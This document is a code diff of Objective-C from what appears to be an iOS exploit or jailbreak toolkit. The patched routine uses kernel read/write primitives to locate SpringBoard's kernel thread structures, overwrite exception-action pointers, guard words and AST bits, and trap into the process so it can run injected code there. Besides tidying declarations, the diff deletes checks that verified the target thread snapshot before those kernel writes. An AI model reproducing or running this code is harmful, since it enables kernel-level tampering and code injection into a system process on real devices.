@@ -338,17 +338,12 @@ static BOOL RCPrepareCrossProcessExceptionReply(uint64_t kernelThread, uint64_t 
 static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro, mach_port_t dummyThreadMach, uint64_t dummyThread, uint64_t dummyTro, exception_mask_t masks,
                                            mach_port_t exceptionPort, const RCDuoTROPostWakePlan* postWake, BOOL* actionsMayBeInstalled, BOOL* dummyMutexSafe, krw_log_block_t logger, NSError** error) {
     const RCDemoLayout* o = RCDemoCurrentLayout();
-    pthread_t helperPthread = NULL;
-    mach_port_t helperMach = MACH_PORT_NULL;
-    uint64_t helperThread = 0;
-    pthread_t wakePthread = NULL;
-    mach_port_t wakeMach = MACH_PORT_NULL;
-    uint64_t wakeThread = 0;
+    pthread_t helperPthread = NULL, wakePthread = NULL;
+    mach_port_t helperMach = MACH_PORT_NULL, wakeMach = MACH_PORT_NULL;
+    uint64_t helperThread = 0, wakeThread = 0;
     RCDuoMutexWakeContext* wakeContext = NULL;
     uint32_t ownerCtid = 0;
-    BOOL helperResumed = NO;
-    BOOL wakeThreadReleased = NO;
-    BOOL success = NO;
+    BOOL helperResumed = NO, wakeThreadReleased = NO, success = NO;
     if (actionsMayBeInstalled) *actionsMayBeInstalled = NO;
     if (dummyMutexSafe) *dummyMutexSafe = YES;
     void* setPorts = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
@@ -667,33 +662,22 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!gRCDuoWorkerIO.state || gRCDuoWorkerIO.pendingScript) return RCFail(error, 68, @"RemoteCall requires an authenticated worker I/O session on this boot");
     const RCDemoLayout* o = RCDemoCurrentLayout();
     NSError* operationError = nil;
-    mach_port_t dummyThreadMach = MACH_PORT_NULL;
-    mach_port_t exceptionPort = MACH_PORT_NULL;
-    uint64_t selfTask = 0;
+    mach_port_t dummyThreadMach = MACH_PORT_NULL, exceptionPort = MACH_PORT_NULL;
+    uint64_t selfTask = 0, dummyThread = 0, dummyTro = 0;
     uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
-    uint64_t targetListHead = 0, targetPrev = 0;
     uint32_t targetCtid = 0;
     uint32_t selfSharedCacheSlide = 0, targetSharedCacheSlide = 0;
-    uint64_t dummyThread = 0, dummyTro = 0;
-    uint64_t targetOriginalOptions = 0;
-    uint64_t targetOriginalMachineFlagsWord = 0;
-    uint64_t originalActionsPointer = 0;
-    uint64_t originalGuardWord = 0;
+    uint64_t targetOriginalOptions = 0, targetOriginalMachineFlagsWord = 0, originalActionsPointer = 0, originalGuardWord = 0;
     uint64_t originalMachInfo = 0, originalCode = 0, originalASTWord = 0;
     uint64_t guardWordAddress = 0, deliverGuardWord = 0;
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
     exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
-    BOOL actionsMayBeInstalled = NO;
-    BOOL dummyMutexSafe = YES;
-    BOOL guardPatched = NO, guardFieldsPatched = NO;
-    BOOL injectionPatched = NO;
-    BOOL postWakeRestored = NO;
-    BOOL firstTrapReceived = NO, pendingActive = NO;
-    BOOL targetParked = NO;
-    BOOL postTargetQuiesced = NO;
-    BOOL targetNoPtrauthEnabled = NO;
+    BOOL actionsMayBeInstalled = NO, dummyMutexSafe = YES, guardPatched = NO, guardFieldsPatched = NO;
+    BOOL injectionPatched = NO, postWakeRestored = NO;
+    BOOL pendingActive = NO;
+    BOOL postTargetQuiesced = NO, targetNoPtrauthEnabled = NO;
     RCDuoAddressSpace addressSpace = {0};
     RCDuoExceptionMessage pending = {0};
     RCDuoThreadState originalState = {0};
@@ -704,7 +688,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!RCResolveProcByName("SpringBoard", &targetProc, &springBoardPID, &operationError)) {
         goto cleanup;
     }
-    if (!RCDemoResolveTaskForProc(targetProc, &targetTask)) {
+    if (!RCDemoResolveTaskForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid)) {
         operationError = RCError(24, @"process task lookup failed");
         goto cleanup;
     }
@@ -717,23 +701,10 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         operationError = RCError(40, @"PID hash target no longer matches live SpringBoard");
         goto cleanup;
     }
-    targetListHead = targetTask + RCTaskThreadsOffset;
-    if (!RCReadPointer(targetListHead, &targetThread, &operationError, @"SpringBoard first thread") ||
-        !RCReadPointer(targetThread + o->thread_t_tro, &targetTro, &operationError, @"SpringBoard thread_ro") ||
-        !RCReadPointer(targetThread + o->thread_task_threads + 8, &targetPrev, &operationError, @"SpringBoard first-thread predecessor") ||
-        !RCRead32(targetThread + o->thread_ctid, &targetCtid, &operationError, @"SpringBoard first-thread ctid")) {
-        goto cleanup;
-    }
-    uint64_t troOwner = 0, troProc = 0, troTask = 0;
-    if (!RCReadPointer(targetTro + RCThreadROOwnerOffset, &troOwner, &operationError, @"thread_ro owner") || !RCReadPointer(targetTro + RCThreadROProcOffset, &troProc, &operationError, @"thread_ro proc") ||
-        !RCReadPointer(targetTro + RCThreadROTaskOffset, &troTask, &operationError, @"thread_ro task") ||
-        !RCRead64(targetTro + RCThreadROActionsOffset, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
+    if (!RCRead64(targetTro + RCThreadROActionsOffset, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
         !RCRead64(targetThread + RCThreadOptionsOffset, &targetOriginalOptions, &operationError, @"target original thread options") ||
-        !RCRead64(targetThread + RCThreadMachineFlagsOffset, &targetOriginalMachineFlagsWord, &operationError, @"target original machine flags") || troOwner != targetThread || troProc != targetProc ||
-        troTask != targetTask || targetPrev != targetListHead || targetCtid == 0) {
-        if (!operationError) operationError = RCError(41, @"SpringBoard head-thread snapshot did not match");
+        !RCRead64(targetThread + RCThreadMachineFlagsOffset, &targetOriginalMachineFlagsWord, &operationError, @"target original machine flags"))
         goto cleanup;
-    }
     BOOL originalActionPortsClear = YES;
     if (!RCExceptionActionPortsAreClear(originalActionsPointer, masks, o->exception_action_size, &originalActionPortsClear, &operationError, @"original target exception actions")) goto cleanup;
     if (!originalActionPortsClear) {
@@ -835,7 +806,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     // The worker arms AST_GUARD only after the action is live.
     injectionPatched = YES;
     if (!RCWaitException(exceptionPort, &pending, 10000, &operationError, @"SpringBoard EXC_GUARD")) goto cleanup;
-    pendingActive = firstTrapReceived = YES;
+    pendingActive = YES;
     if (!RCExceptionIsInjectedGuard(&pending, guardCode)) {
         operationError = RCError(65, [NSString stringWithFormat:@"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx", pending.exception,
                                                                pending.codeCount ? pending.code[0] : 0]);
@@ -957,18 +928,17 @@ cleanup:
             operationError = restoreError;
         }
     }
-    targetParked = pendingActive;
     // After AST issue, only a received exception provides a safe recovery state.
-    if (injectionPatched && !targetParked) {
+    if (injectionPatched && !pendingActive) {
         gRCDuoWorkerIOQuarantined = YES;
         RCLog(logger, @"RC DUO CLEANUP target_quarantined=1 reason=not-parked ast_armed=1 reboot_required=1");
     }
-    if (!injectionPatched && guardFieldsPatched && (targetParked || !actionsMayBeInstalled)) {
+    if (!injectionPatched && guardFieldsPatched && (pendingActive || !actionsMayBeInstalled)) {
         BOOL fieldsRestored = RCWrite64(machInfoAddress, originalMachInfo, NULL, @"cleanup mach_exc info") && RCWrite64(codeAddress, originalCode, NULL, @"cleanup mach_exc code");
         if (fieldsRestored) guardFieldsPatched = NO;
     }
-    BOOL firstGuardPending = pendingActive && firstTrapReceived && pending.exception == EXC_GUARD;
-    if (!injectionPatched && guardPatched && (targetParked || !actionsMayBeInstalled) && !firstGuardPending) {
+    BOOL firstGuardPending = pendingActive && pending.exception == EXC_GUARD;
+    if (!injectionPatched && guardPatched && (pendingActive || !actionsMayBeInstalled) && !firstGuardPending) {
         if (RCWrite64(guardWordAddress, originalGuardWord, NULL, @"cleanup task_exc_guard")) {
             guardPatched = NO;
             RCLog(logger, @"RC DUO CLEANUP guard_restored=1 exact_store=1");
@@ -988,10 +958,9 @@ cleanup:
             RCLog(logger, @"RC DUO CLEANUP reply_failed=%@", replyError.localizedDescription ?: @"unknown");
         } else {
             pendingActive = NO;
-            targetParked = NO;
         }
     }
-    if (!injectionPatched && guardPatched && !targetParked) {
+    if (!injectionPatched && guardPatched && !pendingActive) {
         if (RCWrite64(guardWordAddress, originalGuardWord, NULL, @"post-reply cleanup task_exc_guard")) {
             guardPatched = NO;
             RCLog(logger, @"RC DUO CLEANUP guard_restored=1 exact_store=1");
@@ -1000,7 +969,7 @@ cleanup:
         }
     }
     BOOL helperReleaseSafe = postTargetQuiesced;
-    if (!targetParked && !helperReleaseSafe && MACH_PORT_VALID(dummyThreadMach)) {
+    if (!pendingActive && !helperReleaseSafe && MACH_PORT_VALID(dummyThreadMach)) {
         helperReleaseSafe = RCQuiesceTransport(180000, NULL, @"cleanup-helpers");
     }
     if (MACH_PORT_VALID(dummyThreadMach)) {
